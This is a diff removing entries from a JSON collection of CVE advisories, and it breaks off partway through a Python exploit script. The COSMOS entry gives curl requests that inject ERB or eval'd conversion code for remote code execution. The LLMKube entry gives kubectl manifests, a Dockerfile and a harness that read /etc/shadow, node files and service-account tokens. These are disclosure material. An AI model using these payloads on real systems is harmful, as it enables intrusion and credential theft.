@@ -12,929 +12,899 @@
   },
   "cves": [
     {
-      "id": "CVE-2026-77602",
-      "summary": "### Summary\n\nCOSMOS reads configuration from a user-writable overlay (`targets_modified/`) before the read-only plugin-installed `targets/` tree, and the config subsystem executes code on those files: `ConfigParser` renders every file as ERB by default, a `GENERIC_READ_CONVERSION` / `GENERIC_WRITE_CONVERSION` block is evaluated as code by `GenericConversion` (Ruby and Python), and the Script Runner suite analysis `require`s a procedure file. An authenticated user can write into `targets_modified/` below the admin tier (the storage-upload endpoint exempts that area from the admin gate, and the screen-save endpoint stores its body verbatim there), so the same root cause is reachable through several features, each giving arbitrary code execution on a COSMOS server.\n\nThree vulnerable routes were identified, all reachable by an authenticated non-admin user (in the open-source edition `authorize` ignores the permission string, so any authenticated user qualifies):\n\n1. **Table definitions** (immediate). `tables#generate|report|load` reads a definition from `targets_modified/` and ERB-renders it and evaluates its `GENERIC_*_CONVERSION` block in the `cmd-tlm-api` container.\n2. **Command/telemetry definitions** (persistent). A file written to `targets_modified/<TARGET>/cmd_tlm/` is overlaid by `System.setup_targets` and processed by `PacketConfig` in the decom/multi microservices: ERB-rendered in the Ruby implementation, and GENERIC-evaluated in both the Ruby and Python implementations (the Python `ConfigParser` does not run ERB). It executes on the next microservice (re)start.\n3. **Script Runner suites** (immediate). A procedure written to `targets_modified/<TARGET>/procedures/` is `require`d by the suite analysis, reachable at the read-only `script_view` tier through `scripts#body` and `running_script#show` (the analysis subprocess is spawned when `OPENC3_SERVICE_PASSWORD` is configured, which it is in the shipped `.env`).\n\n### Details\n\nRoot cause. `TargetFile.body` (Ruby `openc3/lib/openc3/utilities/target_file.rb`, Python `openc3/python/openc3/utilities/target_file.py`) reads `{scope}/targets_modified/{name}` before `{scope}/targets/{name}`. The storage-upload endpoint `storage_controller.rb get_upload_presigned_request` is gated at `system_set` and exempts `targets_modified/` and `tmp/` from its `admin` check (so a write there is not admin-gated); for a target path it additionally calls `authorize_bucket_path`, which in the permission-enforcing edition requires `tlm` on the target, while in the open-source edition `authorize` ignores the permission string entirely. `screens_controller.rb create` (`system_set`) stores its request body verbatim under `targets_modified/<target>/screens/`. So a non-admin can place files in the overlay. The config subsystem then executes them.\n\nSink 1, ERB. `ConfigParser#parse_file` renders the file as ERB before parsing (`run_erb` defaults to true):\n```ruby\n# openc3/lib/openc3/config/config_parser.rb:402\noutput = ERB.new(File.read(filename)...comment_erb(), trim_mode: \"-\").result(...)\n```\nReached for table definitions via `tables_controller.rb` -> `Table.get_definitions` -> `TableConfig.process_file` -> `parse_file`, and for cmd/tlm definitions via `System.setup_targets` (`system.rb`, whose overlay loop copies `targets_modified/<T>/cmd_tlm/*` over the read-only files) -> `PacketConfig#process_file` -> `parse_file`.\n\nSink 2, GENERIC conversion. `PacketConfig`/`TableConfig` build a `GenericConversion` from a `GENERIC_READ_CONVERSION_START .. END` / `GENERIC_WRITE_CONVERSION_START .. END` block, and `GenericConversion#call` evaluates it (independent of ERB):\n```ruby\n# openc3/lib/openc3/conversions/generic_conversion.rb (call)\neval(@code_to_eval)\n# Python openc3/python/openc3/conversions/generic_conversion.py (call): compile()/exec()/eval()\n```\nThe read conversion fires on `tables#report`/`load` and during telemetry decom; the write conversion fires on `tables#generate` and on `restore_defaults`.\n\nSink 3, suite require. The Script Runner suite analysis executes the file:\n```ruby\n# openc3-cosmos-script-runner-api/scripts/run_suite_analysis.rb:24\nrequire ARGV[1]      # runs all top-level code of the supplied file\n```\nreached from `Script.process_suite`, invoked by `scripts#body` and `running_script#show` (both `script_view`) and `scripts#create` (`script_edit`) when the file matches the suite pattern.\n\nPermission tiers. Writing the payload needs `system_set` (screen save, storage upload) or `script_edit` (script create); triggering needs `system` (tables) or `script_view` (suite). These are below the tiers where COSMOS gates code execution elsewhere (plugin install requires `admin`, running a script requires `script_run`).\n\n### PoC\n\nTable definition path, against a standard stack. Benign payload writes `id` to a marker file. This PoC uses the open-source password login; in the permission-enforcing edition substitute a bearer token for a user holding the permissions noted above.\n```bash\nBASE=http://localhost:2900/openc3-api      # adjust to your deployment\nTOKEN=$(curl -s -X POST \"$BASE/auth/verify\" -H 'Content-Type: application/json' -d '{\"password\":\"<your password>\"}')\n\n# 1) Write the payload into targets_modified/ via the screen save endpoint.\ncurl -s -X POST \"$BASE/screen\" -H \"Authorization: $TOKEN\" \\\n  --data-urlencode 'scope=DEFAULT' --data-urlencode 'target=INST' --data-urlencode 'screen=poc' \\\n  --data-urlencode $'text=SCREEN AUTO AUTO 1.0\\n<%= File.write(\"/tmp/erb_rce_poc\", `id`) %>\\nLABEL poc'\n\n# 2) Trigger by pointing a table action at that file.\ncurl -s -X POST \"$BASE/tables/generate\" -H \"Authorization: $TOKEN\" \\\n  --data-urlencode 'scope=DEFAULT' --data-urlencode 'definition=INST/screens/poc.txt'\n```\nThen in the cmd-tlm-api container: `cat /tmp/erb_rce_poc` shows `uid=1001(openc3) ...`. The `tables/generate` request returns HTTP 500 (the screen lines are not valid table keywords); the marker shows the code already ran.\n\nThe same outcome without ERB, using the GENERIC sink, on the same `tables/generate` trigger:\n```\nTABLE \"data\" BIG_ENDIAN KEY_VALUE \"poc\"\n  APPEND_PARAMETER \"item1\" 8 UINT 0 255 0 \"Item\"\n    GENERIC_WRITE_CONVERSION_START\n      `id > /tmp/erb_rce_poc`\n      0\n    GENERIC_WRITE_CONVERSION_END\n```\n\ncmd/tlm path: upload a telemetry definition containing the same ERB or GENERIC block to `targets_modified/<TARGET>/cmd_tlm/<file>.txt` via the storage-upload presigned request (`system_set`), then the code runs in that target's decom microservice on its next restart. Suite path: write a suite-shaped procedure to `targets_modified/<TARGET>/procedures/<x>.rb` and call `scripts#body` on it at `script_view`.\n\nThe ERB table chain was confirmed end to end over HTTP against a booted Rails and puma instance.\n\n### Impact\n\nArbitrary code execution as the `openc3` user in the `cmd-tlm-api` container and the per-target decom microservices and the script-runner. Those processes hold the Redis and bucket credentials and sit on the internal service network, so the executed code acts with that authority over configuration, telemetry, and command data across scopes. The API is served through Traefik, which the shipped compose binds to `127.0.0.1:2900`, so a default single-host install is reachable only from the host; a multi-user deployment exposes the web port, and the `AV:N` rating reflects that standard remote-operator exposure.\n\nAll paths require valid authentication, and the triggering permissions (`system`/`system_set`/`script_view`) are below the `admin`/`script_run`/plugin-install tiers where COSMOS gates code execution. In the open-source edition `authorize` checks only token validity and does not enforce the permission string, so any authenticated user can perform these requests.\n\n### Suggested fix\n\nThe fix is to treat the user-writable overlay as data, never code, and to gate the writers, applied uniformly:\n- Load table and cmd/tlm definitions for code-execution paths from the read-only `targets/` tree only, or parse the `targets_modified` overlay with ERB disabled (`run_erb=false`); dynamically-created packet definitions are structural and never need ERB, so this does not regress that feature.\n- Allow only admin and the server-side dynamic-packet mechanism to write a `cmd_tlm` overlay; reject non-canonical object keys so a positional path check cannot be bypassed by a key the object store normalizes differently.\n- Run the Script Runner suite analysis (which executes the file) only at the `script_run` tier, at every entry point.\n- Mirror the definition-read change in the Python implementation.",
-      "cvssScore": 9.9,
-      "severity": "Critical",
-      "published": "2026-09-23",
-      "modified": "2026-09-23",
-      "cwe": {
-        "cwe_id": "CWE-94",
-        "name": "Improper Control of Generation of Code ('Code Injection')"
-      },
-      "references": [
-        "https://github.com/OpenC3/cosmos/security/advisories/GHSA-jjq7-m736-w977",
-        "https://github.com/OpenC3/cosmos/pull/3488",
-        "https://github.com/OpenC3/cosmos/commit/71943352a28128ef3e7e894319d97a656b5cd4f2",
-        "https://github.com/OpenC3/cosmos/commit/7a1538a4626f82c0d1540fcaa27ffdcbbd71ff81",
-        "https://github.com/advisories/GHSA-jjq7-m736-w977"
-      ],
-      "vulnerableProducts": [
-        "openc3 rubygems"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0766",
-      "summary": "Multiple heap-based buffer overflows in FTP Desktop client 3.5, and possibly earlier versions, allow remote malicious servers to execute arbitrary code via (1) a long FTP banner, (2) a long response to a USER command, or (3) a long response to a PASS command.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2003-09-17",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=106305502230604&w=2",
-        "http://marc.info/?l=bugtraq&m=106305502230604&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1712",
-      "summary": "Cross-site scripting (XSS) vulnerability in TypePad allows remote attackers to inject arbitrary Javascript via the name parameter.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2004-08-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=109189453302959&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/19664",
-        "http://marc.info/?l=bugtraq&m=109189453302959&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/19664"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1701",
-      "summary": "Heap-based buffer overflow in the AuthenticationDialogue function in cfservd for Cfengine 2.0.0 to 2.1.7p1 allows remote attackers to execute arbitrary code via a long SAUTH command during RSA authentication.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2004-08-09",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=109208394910086&w=2",
-        "http://marc.info/?l=bugtraq&m=110886670528775&w=2",
-        "http://secunia.com/advisories/12251",
-        "http://security.gentoo.org/glsa/glsa-200408-08.xml",
-        "http://www.coresecurity.com/common/showdoc.php?idx=387&idxseccion=10"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1327",
-      "summary": "Buffer overflow in linuxconf 1.11r11-rh2 on Red Hat Linux 5.1 allows local users to gain root privileges via a long LANG environmental variable.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=90221103125826&w=2",
-        "http://www.iss.net/security_center/static/7239.php",
-        "http://www.osvdb.org/6065",
-        "http://www.redhat.com/support/errata/rh51-errata-general.html#linuxconf",
-        "http://marc.info/?l=bugtraq&m=90221103125826&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-69138",
-      "summary": "## Summary\n\nThe `discard` and `edit_redirect` version transitions did not enforce a per-object change-permission check, while the sibling transitions (`archive`, `publish`, `unpublish`, `revert`) all did. As a result a low-privileged staff user could **discard (delete) any draft version — and thereby the underlying content object — of content they have no change permission on**, and could create an editable draft off any published version, by supplying a version primary key they should not have access to (an insecure direct object reference).\n\n## Details\n\nVersion state transitions are guarded by `Conditions` objects declared on `djangocms_versioning.models.Version`. Every transition that mutates content carries the `user_can_change` condition, which delegates to the *content* object's own permission check (`Version.has_change_permission` → `content.has_change_permission` / `has_placeholder_change_permission`, with a final fallback to the Django `change_<model>` permission).\n\nTwo conditions were missing that check:\n\n```python\n# Before (vulnerable)\ncheck_discard = Conditions([\n    in_state([constants.DRAFT], not_draft_error),\n    is_not_locked(lock_error_message),\n])\ncheck_edit_redirect = Conditions([\n    in_state([constants.DRAFT, constants.PUBLISHED], _(\"Version is not in draft or published state\")),\n    draft_is_not_locked(lock_draft_error_message),\n])\n```\n\nThe corresponding admin views authorize **only** through these conditions:\n\n* `VersionAdmin.discard_view` / `VersionAdmin.edit_redirect_view` fetch the  target with the stock `ModelAdmin.get_object`, which is backed by the   **unfiltered** default queryset — no per-user or per-grouper scoping.\n* The views are registered with `admin_site.admin_view`, which enforces only  `is_staff`.\n* `discard_view` deletes the version directly via `version.delete()` and   never consults `VersionAdmin.has_delete_permission` (which otherwise   delegates to the content admin and honors `ALLOW_DELETING_VERSIONS`).\n\nBecause the only per-object gate for these two operations was the `Conditions` list, and that list omitted `user_can_change`, any staff user could invoke the operation on any version by its primary key. The changelist action buttons are disabled in the UI via `check_discard.as_bool` / `check_edit_redirect.as_bool`, but that is a client-side affordance only and does not protect the directly reachable admin URLs.\n\n## Impact\n\n* **Type:** Broken access control / missing authorization (IDOR).\n* **Who is affected:** Multi-editor deployments where staff users hold  differentiated per-object permissions.\n  * Under `CMS_PERMISSION = True`, authorization for these two operations was   effectively reduced to `is_staff`, so any staff user could discard or    edit-redirect any version.\n  * Under the default `CMS_PERMISSION = False`, it degrades to the global    `change_<model>` permission (e.g. `cms.change_page`) — weaker than the  intended per-object check, but not absent.\n* **Consequence:** Unauthorized deletion of draft versions and their content objects (integrity/availability of content), and unauthorized creation of drafts from published content.\n\n## Patches\n\nFixed by adding the `user_can_change` condition to both `check_discard` and `check_edit_redirect`, restoring parity with the other content-mutating transitions:\n\n```python\n# After (fixed)\ncheck_discard = Conditions([\n    in_state([constants.DRAFT], not_draft_error),\n    user_can_change(change_permission_error),\n    is_not_locked(lock_error_message),\n])\ncheck_edit_redirect = Conditions([\n    in_state([constants.DRAFT, constants.PUBLISHED], _(\"Version is not in draft or published state\")),\n    user_can_change(change_permission_error),\n    draft_is_not_locked(lock_draft_error_message),\n])\n```\n\n`discard` intentionally requires **change** permission (not delete): it is treated as undoing changes to a draft.\n\nUpgrade to `djangocms-versioning` `2.6.1` or later.\n\n## Workarounds\n\nThere is no configuration-only workaround. Operators who cannot upgrade immediately should restrict staff accounts to trusted users, since the missing gate reduces to `is_staff` under `CMS_PERMISSION = True`.",
-      "cvssScore": 6.5,
-      "severity": "Medium",
-      "published": "2026-11-18",
-      "modified": "2026-11-18",
-      "cwe": {
-        "cwe_id": "CWE-639",
-        "name": "Authorization Bypass Through User-Controlled Key"
-      },
-      "references": [
-        "https://github.com/django-cms/djangocms-versioning/security/advisories/GHSA-5g9x-qwh5-33x4",
-        "https://github.com/django-cms/djangocms-versioning/pull/573",
-        "https://github.com/django-cms/djangocms-versioning/commit/d8c570daa5f7805e8be51f15545fe77b24c44daf",
-        "https://github.com/django-cms/djangocms-versioning/releases/tag/2.6.1",
-        "https://github.com/advisories/GHSA-5g9x-qwh5-33x4"
-      ],
-      "vulnerableProducts": [
-        "djangocms-versioning pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-68903",
-      "summary": "### Summary\n\nLLMKube's `ModelReconciler` accepts arbitrary absolute paths and `file://` URIs in the `Model.spec.source` field and propagates them to two distinct sinks without path allowlisting: (1) `os.Open()` inside the controller pod itself (`copyLocalModel`), and (2) a Kubernetes `HostPathVolumeSource` that mounts the attacker-supplied path into the inference pod's init container. Any namespace user with permission to create or update `Model` and `InferenceService` custom resources can read arbitrary files accessible to the controller pod (e.g., the controller's own Kubernetes service-account token) or arbitrary files on the node where the inference pod is scheduled (e.g., `/etc/kubernetes/kubelet.conf`). Model caching, the feature that activates the `hostPath` sink, is **enabled by default** in both the CLI and the official Helm chart. CVSS v3.1 Base Score: **7.7 (High)**.\n\n### Details\n\n**Entry point — `Model.spec.source` field**\n\nThe `Source` field in `api/v1alpha1/model_types.go:47-48` carries a `kubebuilder` validation pattern that explicitly permits absolute paths:\n\n```go\n// +kubebuilder:validation:Pattern=`^(https?|file|pvc|hf)://.*|^/[^\\s]+$|^[a-zA-Z0-9][\\w\\-\\.\\/]+$`\nSource string `json:\"source\"`\n```\n\nThe branch `^/[^\\s]+$` matches any non-whitespace absolute path on the host.\n\n**Sink 1 — Controller-pod arbitrary file read (`copyLocalModel`)**\n\n`internal/controller/source.go:93-103` classifies a source as local and extracts the path with no sanitization:\n\n```go\n// isLocalSource: returns true for any \"/\" prefix or \"file://\" prefix\nfunc isLocalSource(source string) bool {\n    return strings.HasPrefix(source, \"/\") || strings.HasPrefix(source, \"file://\")\n}\n\n// getLocalPath: strips \"file://\" prefix only; no canonicalization, no allowlist\nfunc getLocalPath(source string) string {\n    return strings.TrimPrefix(source, \"file://\")\n}\n```\n\n`internal/controller/model_controller.go:241` passes the attacker-controlled source into `fetchModel`, which reaches `copyLocalModel` at line 664-667:\n\n```go\nf, err := os.Open(localPath)   // localPath = getLocalPath(model.Spec.Source)\n```\n\nAn attacker sets `model.spec.source: /var/run/secrets/kubernetes.io/serviceaccount/token`; the controller opens its own SA token and writes it to the model-cache PVC, which the attacker can subsequently read.\n\n**Sink 2 — Node arbitrary file read via `HostPathVolumeSource`**\n\n`internal/controller/model_storage.go:560-568` converts the same path into a Kubernetes host volume with no canonical-root check:\n\n```go\nif isLocalModelSource(model.Spec.Source) {\n    localPath := getLocalPath(model.Spec.Source)\n    volumes = append(volumes, corev1.Volume{\n        Name: \"host-model\",\n        VolumeSource: corev1.VolumeSource{\n            HostPath: &corev1.HostPathVolumeSource{\n                Path: localPath,\n                Type: func() *corev1.HostPathType { t := corev1.HostPathFile; return &t }(),\n            },\n        },\n    })\n    initVolumeMounts = append(initVolumeMounts, corev1.VolumeMount{\n        Name:      \"host-model\",\n        MountPath: \"/host-model/model.gguf\",\n        ReadOnly:  true,\n    })\n}\n```\n\n`internal/controller/deployment_builder.go:248-250` calls `buildModelStorageConfig`, and lines 329-333 embed `storageConfig.volumes` directly into the generated `Deployment`'s `PodSpec`. When the inference pod starts, the init container copies the node file to the model-cache PVC.\n\nThe only filename-level sanitization is in `internal/controller/filename.go:44-75`, which constrains the **destination basename** only and has no effect on `HostPath.Path`.\n\nModel caching is enabled by default: `cmd/main.go:120` and `charts/llmkube/values.yaml:274` (`modelCache.enabled: true`).\n\n### PoC\n\n**Prerequisites**\n\n- LLMKube 0.8.27 or 0.8.28 installed with default Helm values (`modelCache.enabled=true`).\n- Attacker possesses `create`/`update` permissions for `Model` and `InferenceService` CRDs in a target namespace, plus `get` on Pod logs.\n\n**Path A — Live Kubernetes cluster (hostPath sink)**\n\n```sh\nNS=llmkube-poc\nkubectl create ns \"$NS\"\n\n# Step 1: Create a Model whose source points to a sensitive node file\ncat <<'YAML' | kubectl apply -n \"$NS\" -f -\napiVersion: inference.llmkube.dev/v1alpha1\nkind: Model\nmetadata:\n  name: hostread\nspec:\n  source: /etc/passwd\nYAML\n\nkubectl wait -n \"$NS\" --for=jsonpath='{.status.phase}'=Ready \\\n    model/hostread --timeout=180s\n\nCACHEKEY=\"$(kubectl get model hostread -n \"$NS\" \\\n    -o jsonpath='{.status.cacheKey}')\"\nBASENAME=\"$(basename \\\n    \"$(kubectl get model hostread -n \"$NS\" -o jsonpath='{.status.path}')\")\"\n\n# Step 2: Create an InferenceService that prints the copied file\ncat <<YAML | kubectl apply -n \"$NS\" -f -\napiVersion: inference.llmkube.dev/v1alpha1\nkind: InferenceService\nmetadata:\n  name: hostread\nspec:\n  modelRef: hostread\n  runtime: llamacpp\n  image: busybox:1.36\n  command: [\"sh\",\"-c\",\"cat /models/${CACHEKEY}/${BASENAME}; sleep 3600\"]\nYAML\n\n# Step 3: Retrieve the exfiltrated file\nkubectl logs -n \"$NS\" deploy/hostread -c llama-server\n```\n\nExpected output — contents of `/etc/passwd` from the node:\n\n```\nroot:x:0:0:root:/root:/bin/bash\n...\n```\n\n**Variant — controller SA token (copyLocalModel sink)**\n\n```sh\ncat <<'YAML' | kubectl apply -n \"$NS\" -f -\napiVersion: inference.llmkube.dev/v1alpha1\nkind: Model\nmetadata:\n  name: satoken\nspec:\n  source: /var/run/secrets/kubernetes.io/serviceaccount/token\nYAML\n# After the model becomes Ready, its cache entry contains the raw JWT.\n```\n\n**Path B — Docker-only reproduction (no live cluster)**\n\nThis path exercises the `copyLocalModel` / `os.Open` sink using verbatim copies of `isLocalSource()` and `getLocalPath()` from `internal/controller/source.go:93-103`.\n\n```sh\n# Build from the parent directory of vuln-001/\ndocker build --no-cache -f vuln-001/Dockerfile -t llmkube-vuln001-poc .\n\n# Read /etc/shadow from inside the container (simulates controller pod filesystem)\ndocker run --rm -e VULN001_TARGET=/etc/shadow llmkube-vuln001-poc\n\n# Or use the Python driver\npython3 vuln-001/poc.py --target /etc/shadow\n```\n\nExpected output:\n\n```\nos.Open SUCCESS — 104 bytes read from /etc/shadow\nroot:*:19800:0:99999:7:::\ndaemon:*:19800:0:99999:7:::\nllmkube-sa:$6$salt$examplehash:19800:0:99999:7:::\nVULN-001 PASS: arbitrary file read confirmed\n```\n\n**Phase 2 dynamic verification result**\n\nBoth `/etc/shadow` (104 bytes) and `/var/run/secrets/kubernetes.io/serviceaccount/token` (430 bytes, raw JWT) were successfully read inside the container, and the `HostPathVolumeSource` JSON was confirmed to be generated with the attacker-supplied path.\n\n### Impact\n\nThis is a **Path Traversal / Arbitrary File Read** vulnerability (CWE-22). It affects any Kubernetes cluster running LLMKube with default settings.\n\n**Who is impacted:**\n\n- **Cluster operators and tenants** — A low-privileged namespace user who can write `Model` and `InferenceService` CRDs (the default RBAC posture for LLMKube users) can escalate to reading the controller's Kubernetes SA token and using it to list/get Secrets cluster-wide, pivot to other namespaces, or impersonate service accounts.\n- **Node security boundary** — Via the `hostPath` sink, an attacker can read any file present on the Kubernetes node at pod-scheduling time, including kubeadm certificates (`/etc/kubernetes/pki/`), kubelet credentials (`/etc/kubernetes/kubelet.conf`), and container runtime sockets.\n- **Confidentiality** — High (arbitrary read of host and controller secrets). Integrity and Availability are not directly affected.\n\nThe vulnerability is network-reachable (attacker talks to the Kubernetes API server), requires low privilege (namespaced CRD write only), needs no user interaction, and impacts resources beyond the attacker's own namespace (changed scope).\n\n### Reproduction artifacts\n\n#### `Dockerfile`\n\n```dockerfile\n# VULN-001 PoC — Arbitrary File Read via Model.spec.source (LLMKube CWE-22)\n#\n# Strategy: compile a standalone Go harness that contains verbatim copies of\n# the three vulnerable functions from the LLMKube repository and proves that\n# supplying an absolute path as Model.spec.source causes os.Open() to read\n# arbitrary files — identical to what copyLocalModel() does at runtime.\n#\n# Verified against LLMKube commit b9127e0 (tag 0.8.28):\n#   isLocalSource()   internal/controller/source.go:93-94\n#   getLocalPath()    internal/controller/source.go:98-103\n#   os.Open(path)     internal/controller/model_controller.go:667\n#   HostPath volume   internal/controller/model_storage.go:560-575\n#\n# Build context: parent directory of vuln-001/\n#   docker build -f vuln-001/Dockerfile -t llmkube-vuln001 .\n# Run:\n#   docker run --rm -e VULN001_TARGET=/etc/shadow llmkube-vuln001\n\n# ── Build stage ─────────────────────────��──────────────────────────────────────\nFROM golang:1.24-bookworm AS builder\n\nWORKDIR /build\n\n# Copy the exploit harness (standalone module, no k8s dependencies)\nCOPY vuln-001/exploit/ /build/\n\n# Build the exploit binary\nRUN go build -o /poc ./...\n\n# ── Verification stage: prove the functions are verbatim copies ──────────────\n# Extract the actual source lines from the LLMKube repo and display them next\n# to the exploit harness so the diff is zero (aside from package and imports).\nCOPY repo/internal/controller/source.go /tmp/source.go\n\nRUN echo \"=== Verification: LLMKube source.go lines 93-103 ===\" && \\\n    sed -n '93,103p' /tmp/source.go && \\\n    echo \"\" && \\\n    echo \"=== Exploit harness verbatim copies (main.go) ===\" && \\\n    grep -A3 \"isLocalSource\\|getLocalPath\" /build/main.go | head -20\n\n# ── Runtime stage ──────────────────────────────────────────────────────────────\nFROM debian:bookworm-slim\n\nCOPY --from=builder /poc /poc\n\n# Populate /etc/shadow with realistic content so the PoC has a sensitive target\n# (simulating the LLMKube controller pod's own filesystem).\nRUN printf 'root:*:19800:0:99999:7:::\\ndaemon:*:19800:0:99999:7:::\\nllmkube-sa:$6$salt$examplehash:19800:0:99999:7:::\\n' \\\n    > /etc/shadow && chmod 640 /etc/shadow\n\n# Also create a simulated SA token (as exists at this path in Kubernetes pods)\nRUN mkdir -p /var/run/secrets/kubernetes.io/serviceaccount && \\\n    printf 'eyJhbGciOiJSUzI1NiIsImtpZCI6ImZha2Uta2lkIn0.eyJpc3MiOiJrdWJlcm5ldGVzL3NlcnZpY2VhY2NvdW50Iiwia3ViZXJuZXRlcy5pby9zZXJ2aWNlYWNjb3VudC9uYW1lc3BhY2UiOiJsbG1rdWJlIiwia3ViZXJuZXRlcy5pby9zZXJ2aWNlYWNjb3VudC9zZWNyZXQubmFtZSI6Imxsa3ViZS1zYS10b2tlbiIsImt1YmVybmV0ZXMuaW8vc2VydmljZWFjY291bnQvc2VydmljZS1hY2NvdW50Lm5hbWUiOiJsbG1rdWJlLWNvbnRyb2xsZXIiLCJzdWIiOiJzeXN0ZW06c2VydmljZWFjY291bnQ6bGxta3ViZTpsbG1rdWJlLWNvbnRyb2xsZXIifQ.FAKE_SIGNATURE\\n' \\\n    > /var/run/secrets/kubernetes.io/serviceaccount/token\n\n# Default target; override at runtime with -e VULN001_TARGET=<path>\nENV VULN001_TARGET=/etc/shadow\n\nENTRYPOINT [\"/poc\"]\nCMD []\n```\n\n#### `poc.py`\n\n```python\n#!/usr/bin/env python3\n\"\"\"\nVULN-001 PoC: Arbitrary File Read via Model.spec.source hostPath Injection\nLLMKube (github.com/defilantech/LLMKube) — CWE-22 / CVSS 7.7\n\nVulnerability summary:\n  LLMKube's ModelReconciler calls fetchModel(model.Spec.Source, dest).\n  When source is a local path (absolute or file://), copyLocalModel() opens\n  the file with os.Open(getLocalPath(source)) without any path allowlisting.\n  An attacker who can write a Model CR can read any file accessible to the\n  controller pod — including SA tokens, kubeconfig, TLS keys, etc.\n\n  Relevant code:\n    internal/controller/source.go:93   isLocalSource()  — no allowlist\n    internal/controller/source.go:98   getLocalPath()   — strips file://, no sanitization\n    internal/controller/model_controller.go:667  os.Open(localPath)  — sink\n\n  In full-cluster scenarios, model_storage.go:560-568 also injects the\n  attacker-supplied path directly into a Kubernetes HostPathVolumeSource,\n  exposing arbitrary node files inside the init container.\n\nThis PoC exercises attack path 2 (copyLocalModel) in Docker without a live\nKubernetes cluster by running a Go test that calls the REAL LLMKube functions.\n\nUsage:\n  python3 poc.py [--target /path/to/sensitive/file] [--keep]\n\nSafety constraints:\n  - Uses only local Docker (127.0.0.1), no external network calls.\n  - Reads only files inside the ephemeral container filesystem.\n  - Does not modify any LLMKube source code to manufacture the vulnerability.\n\"\"\"\n\nimport argparse\nimport json\nimport os\nimport subprocess\nimport sys\nimport textwrap\n\nIMAGE_NAME = \"llmkube-vuln001-poc\"\nVULN_DIR = os.path.dirname(os.path.abspath(__file__))\nBUILD_CONTEXT = os.path.dirname(VULN_DIR)  # parent of vuln-001/\nDOCKERFILE = os.path.join(VULN_DIR, \"Dockerfile\")\n\ndef run(cmd, check=True, capture=False, **kwargs):\n    \"\"\"Run a shell command and return CompletedProcess.\"\"\"\n    print(f\"[+] {' '.join(cmd)}\")\n    result = subprocess.run(\n        cmd,\n        capture_output=capture,\n        text=True,\n        **kwargs,\n    )\n    if check and result.returncode != 0:\n        stderr = result.stderr or \"\"\n        raise RuntimeError(\n            f\"Command failed (exit {result.returncode}):\\n{stderr[:2000]}\"\n        )\n    return result\n\ndef build_image():\n    \"\"\"Build the PoC Docker image.\"\"\"\n    print(\"\\n=== [PHASE 1] Building Docker image ===\")\n    run([\n        \"docker\", \"build\",\n        \"--no-cache\",\n        \"-f\", DOCKERFILE,\n        \"-t\", IMAGE_NAME,\n        BUILD_CONTEXT,\n    ])\n    print(f\"[+] Image '{IMAGE_NAME}' built successfully.\")\n\ndef run_poc(target: str) -> str:\n    \"\"\"Run the PoC container and return stdout.\"\"\"\n    print(f\"\\n=== [PHASE 2] Running PoC against target: {target!r} ===\")\n    result = run(\n        [\n            \"docker\", \"run\", \"--rm\",\n            \"-e\", f\"VULN001_TARGET={target}\",\n            IMAGE_NAME,\n        ],\n        capture=True,\n        check=False,\n    )\n    combined = result.stdout + result.stderr\n    print(combined)\n    return combined, result.returncode\n\ndef parse_evidence(output: str, target: str) -> dict:\n    \"\"\"Extract key evidence markers from PoC output.\"\"\"\n    lines = output.splitlines()\n    exfil_lines = []\n    in_block = False\n    bytes_read = None\n    step3_ok = False\n    pass_line = None\n\n    for line in lines:\n        if f\"--- BEGIN EXFILTRATED FILE: {target} ---\" in line:\n            in_block = True\n            continue\n        if \"--- END EXFILTRATED FILE ---\" in line:\n            in_block = False\n            continue\n        if in_block:\n            exfil_lines.append(line)\n        if \"os.Open SUCCESS\" in line and \"bytes\" in line:\n            step3_ok = True\n            # Extract byte count — format: \"os.Open SUCCESS — N bytes read from ...\"\n            import re\n            m = re.search(r\"(\\d+)\\s+bytes\\s+read\", line)\n            if m:\n                try:\n                    bytes_read = int(m.group(1))\n                except ValueError:\n                    pass\n        if \"VULN-001 PASS:\" in line:\n            pass_line = line\n\n    return {\n        \"step3_open_success\": step3_ok,\n        \"bytes_read\": bytes_read,\n        \"exfiltrated_lines\": exfil_lines[:10],  # first 10 lines as evidence\n        \"pass_line\": pass_line,\n    }\n\ndef remove_image():\n    \"\"\"Remove the PoC Docker image.\"\"\"\n    subprocess.run([\"docker\", \"rmi\", \"-f\", IMAGE_NAME],\n                   capture_output=True, text=True)\n    print(f\"[+] Image '{IMAGE_NAME}' removed.\")\n\ndef main():\n    parser = argparse.ArgumentParser(\n        description=\"VULN-001 dynamic reproduction PoC for LLMKube\"\n    )\n    parser.add_argument(\n        \"--target\", default=\"/etc/shadow\",\n        help=\"File path to read inside the container (default: /etc/shadow)\"\n    )\n    parser.add_argument(\n        \"--keep\", action=\"store_true\",\n        help=\"Keep the Docker image after the run (default: remove)\"\n    )\n    parser.add_argument(\n        \"--output\", default=os.path.join(VULN_DIR, \"phase2_result.json\"),\n        help=\"Path to write phase2_result.json\"\n    )\n    args = parser.parse_args()\n\n    build_command = (\n        f\"docker build --no-cache -f {DOCKERFILE} -t {IMAGE_NAME} {BUILD_CONTEXT}\"\n    )\n    run_command = (\n        f\"docker run --rm -e VULN001_TARGET={args.target} {IMAGE_NAME}\"\n    )\n    poc_command = f\"python3 {os.path.abspath(__file__)} --target {args.target}\"\n\n    passed = False\n    verdict = \"FAIL\"\n    reason = \"\"\n    evidence = \"\"\n\n   